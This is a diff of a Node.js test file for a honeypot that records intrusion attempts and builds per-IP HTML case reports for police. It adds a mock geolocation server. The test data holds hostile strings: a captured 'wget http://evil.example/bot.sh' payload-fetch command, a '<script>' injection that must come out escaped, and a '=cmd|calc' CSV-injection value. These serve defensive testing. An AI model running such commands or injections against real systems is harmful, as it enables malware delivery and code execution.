@@ -7,6 +7,15 @@ const fs = require('fs');
 
 const zlib = require('zlib');
 const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'trap-test-'));
+// 假的 IP 位置查詢服務(不連外網)
+const http = require('http');
+const geoHits = [];
+http.createServer((req, res) => {
+  geoHits.push(req.url);
+  res.writeHead(200, { 'Content-Type': 'application/json' });
+  res.end(JSON.stringify({ success: true, country: '台灣', country_code: 'TW', region: '台北市', city: '台北', latitude: 25.03, longitude: 121.56, connection: { asn: 3462, isp: '中華電信', org: 'HiNet' } }));
+}).listen(3879).unref();
+process.env.GEO_API = 'http://localhost:3879';
 const { start, detect } = require('./server');
 const { verify, readTranscript } = require('./evidence');
 const trap = start({ httpPort: 3871, telnetPort: 3872, ftpPort: 3873, evidenceDir: dir, exportsDir: dir + '-exports', dashPath: '/dash', dashPassword: 'pw123', tarpitSeconds: 0, quiet: true });
@@ -128,19 +137,30 @@ function tcp(port, lines, gap = 300) {
   const tar = zlib.gunzipSync(Buffer.from(await r.arrayBuffer())).toString('latin1');
   assert.ok(tar.includes('evidence/log.jsonl') && tar.includes('SHA256SUMS.txt') && tar.includes('hunter2'));
 
-  // 📦 打包案件資料夾
-  r = await fetch(base + '/dash/case', { method: 'POST', headers: { ...auth, 'Content-Type': 'text/plain' }, body: '{}' });
+  // 案件報告(一個 IP 一份,一個 HTML 檔案)
+  // 測試環境都是 127.0.0.1(內部位址不查位置),所以直接測查詢模組
+  const geo = require('./geo');
+  const g = await geo.lookup('203.0.113.9');
+  assert.strictEqual(g.isp, '中華電信');
+  assert.strictEqual(g.asn, 'AS3462');
+  assert.strictEqual(geo.placeText(g), '台灣 台北市 台北');
+  assert.ok(geo.isPrivate('127.0.0.1') && geo.isPrivate('192.168.1.5') && !geo.isPrivate('8.8.8.8'));
+  r = await fetch(base + '/dash/api/events', { headers: auth });
+  const withCases = await r.json();
+  const myCase = withCases.cases.find((c) => c.ip === '127.0.0.1');
+  assert.ok(myCase && myCase.level === 3 && /嘗試登入/.test(myCase.summary));
+  r = await fetch(base + '/dash/report', { method: 'POST', headers: { ...auth, 'Content-Type': 'text/plain' }, body: '{}' });
   assert.strictEqual(r.status, 415); // 防跨站偽造
-  r = await fetch(base + '/dash/case', { method: 'POST', headers: { ...auth, 'Content-Type': 'application/json' }, body: JSON.stringify({ reporter: '測試人<script>', phone: '0900' }) });
+  r = await fetch(base + '/dash/report', { method: 'POST', headers: { ...auth, 'Content-Type': 'application/json' }, body: JSON.stringify({ ip: '127.0.0.1', reporter: '測試人<script>', phone: '0900' }) });
   assert.strictEqual(r.status, 200);
-  const zipBuf = Buffer.from(await r.arrayBuffer());
-  const pkgName = decodeURIComponent(r.headers.get('X-Package-Name'));
-  assert.strictEqual(zipBuf.subarray(0, 2).toString(), 'PK');
-  assert.strictEqual(require('crypto').createHash('sha256').update(zipBuf).digest('hex'), r.headers.get('X-Package-Sha256'));
-  const zipText = zipBuf.toString('utf8');
-  for (const f of ['00_請先看我_案件報告.html', '01_事件清單.csv', '02_攻擊者IP清單.csv', '03_連線錄影/', '04_原始證據/log.jsonl', '05_驗證工具/verify.js', 'SHA256SUMS.txt', '案件資訊.txt']) assert.ok(zipText.includes(pkgName + '/' + f), f);
-  assert.ok(fs.existsSync(path.join(dir, '..', path.basename(dir) + '-exports', pkgName + '.zip')));
-  assert.ok(trap.events.some((e) => e.type === 'export' && e.packageSha256 === r.headers.get('X-Package-Sha256')));
+  const rep = await r.text();
+  assert.strictEqual(require('crypto').createHash('sha256').update(rep).digest('hex'), r.headers.get('X-Report-Sha256'));
+  assert.match(decodeURIComponent(r.headers.get('X-Report-Name')), /^網路攻擊事件報告_127\.0\.0\.1\.html$/);
+  for (const t of ['事件經過', '來源 IP 資料', '完整時間軸', '連線錄影', '請求原文', '證據保全說明', '完整原始紀錄', 'wget http://evil.example/bot.sh', 'hunter2', '完整,未遭竄改']) assert.ok(rep.includes(t), t);
+  assert.ok(!rep.includes('<script>') && rep.includes('測試人&lt;script&gt;')); // 對方送來的東西不會在警方電腦上執行
+  assert.ok(trap.events.some((e) => e.type === 'export' && e.caseIp === '127.0.0.1' && e.packageSha256 === r.headers.get('X-Report-Sha256')));
+  r = await fetch(base + '/dash/report', { method: 'POST', headers: { ...auth, 'Content-Type': 'application/json' }, body: JSON.stringify({ ip: '9.9.9.9' }) });
+  assert.strictEqual(r.status, 404);
   const { csvCell } = require('./casefile');
   assert.strictEqual(csvCell('=cmd|calc'), `"'=cmd|calc"`);
   assert.ok(verify(dir).ok);
